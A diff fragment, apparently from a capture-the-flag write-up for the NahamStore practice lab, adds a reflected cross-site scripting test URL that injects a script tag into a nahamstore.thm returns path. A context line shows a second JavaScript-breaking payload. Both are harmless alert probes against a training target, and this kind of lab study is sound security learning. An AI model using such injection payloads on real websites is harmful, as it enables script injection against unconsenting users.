@@ -35,6 +35,8 @@ payload =>';alert(1);//
 
 # 5
 
+    http://nahamstore.thm/returns/1auth=<script>alert(1)</script>
+
 <img width="1599" height="820" alt="4" src="https://github.com/user-attachments/assets/759d69cf-4b5a-4a9a-b847-2a8e65ee7a57" />
 
 # 6 
